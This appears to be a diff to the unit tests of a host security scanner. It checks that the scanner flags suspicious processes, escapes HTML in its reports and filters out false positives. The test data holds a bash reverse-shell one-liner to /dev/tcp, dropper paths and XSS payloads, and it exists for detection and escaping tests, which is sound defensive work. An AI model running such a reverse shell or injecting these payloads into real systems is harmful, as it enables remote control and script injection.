@@ -21,7 +21,7 @@ from checks import (
     safe_read_text,
 )
 from checks.live_hunt import classify_process_command
-from checks.persistence import scan_text_for_suspicious_lines
+from checks.persistence import is_builtin_wmi_subscription, is_tailscale_ip, scan_text_for_suspicious_lines
 from checks.tools_integrity import classify_extension_manifest
 from report import render_html, write_html_report, write_json_report
 
@@ -64,6 +64,15 @@ class TestHeuristics(unittest.TestCase):
     def test_process_classification_mac_and_win(self) -> None:
         hits_mac = classify_process_command("/tmp/dropper --stealth", is_windows=False)
         self.assertTrue(any(sev == "HIGH" for sev, _ in hits_mac))
+
+        hits_shared_evil = classify_process_command("/Users/Shared/dropper.sh", is_windows=False)
+        self.assertTrue(any(sev == "HIGH" for sev, _ in hits_shared_evil))
+
+        hits_riot = classify_process_command(
+            "/Users/Shared/Riot Games/Riot Client.app/Contents/MacOS/RiotClientServices --agent",
+            is_windows=False,
+        )
+        self.assertEqual(hits_riot, [])
 
         hits_shell = classify_process_command("bash -i >& /dev/tcp/1.2.3.4/4444 0>&1", is_windows=False)
         self.assertTrue(any(sev == "CRITICAL" for sev, _ in hits_shell))
@@ -132,13 +141,27 @@ class TestHeuristics(unittest.TestCase):
             title="<script>alert(1)</script>",
             severity="HIGH",
             summary="Bearer supersecret_token_9876543210",
-            details=["<img src=x onerror=alert(2)>"],
+            details=[f"<img src=x onerror=alert({i})>" for i in range(8)],
+            fix_cmds=["sudo spctl --master-enable", "echo <script>x</script> password=secretPass123"],
         )
         out = render_html([f], {"hostname": "<b>mac</b>", "os": "Darwin", "generated_at": "2026-12-14"})
         self.assertNotIn("<script>alert(1)</script>", out)
-        self.assertNotIn("<img src=x onerror=alert(2)>", out)
+        self.assertNotIn("<img src=x onerror=alert(0)>", out)
         self.assertNotIn("supersecret_token_9876543210", out)
+        self.assertNotIn("secretPass123", out)
         self.assertIn("&lt;script&gt;alert(1)&lt;/script&gt;", out)
+        self.assertIn("copy-btn", out)
+        self.assertIn("sudo spctl --master-enable", out)
+        self.assertIn('<details class="fold"', out)
+
+    def test_false_positive_filters(self) -> None:
+        self.assertTrue(is_tailscale_ip("100.119.76.110"))
+        self.assertTrue(is_tailscale_ip("100.64.0.1"))
+        self.assertFalse(is_tailscale_ip("8.8.8.8"))
+        self.assertFalse(is_tailscale_ip("not-an-ip"))
+
+        self.assertTrue(is_builtin_wmi_subscription("SCM Event Log Filter", "SCM Event Log Consumer", "NTEventLogEventConsumer"))
+        self.assertFalse(is_builtin_wmi_subscription("EvilFilter", "EvilConsumer", "CommandLineEventConsumer"))
 
     def test_permission_error_degrades_gracefully(self) -> None:
         fake = Path("/fake/restricted")
